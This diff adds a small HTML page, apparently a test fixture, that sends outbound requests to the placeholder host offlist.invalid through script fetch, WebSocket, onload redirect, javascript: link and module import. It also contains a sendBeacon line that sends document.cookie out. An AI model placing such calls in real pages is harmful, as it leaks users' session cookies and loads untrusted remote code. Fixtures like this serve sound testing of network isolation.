@@ -1,0 +1,13 @@
+<!doctype html>
+<html><head><title>Interactive appendix</title>
+<script>
+fetch("https://offlist.invalid/url-script");
+navigator.sendBeacon("https://offlist.invalid/beacon", document.cookie);
+const socket = new WebSocket("ws://offlist.invalid/socket");
+</script>
+</head>
+<body onload="location.href='https://offlist.invalid/onload'">
+<p>Interactive appendix: the charts need scripts.</p>
+<a href="javascript:fetch('https://offlist.invalid/javascript-url')">Open the chart</a>
+<script type="module">import "https://offlist.invalid/module.js";</script>
+</body></html>
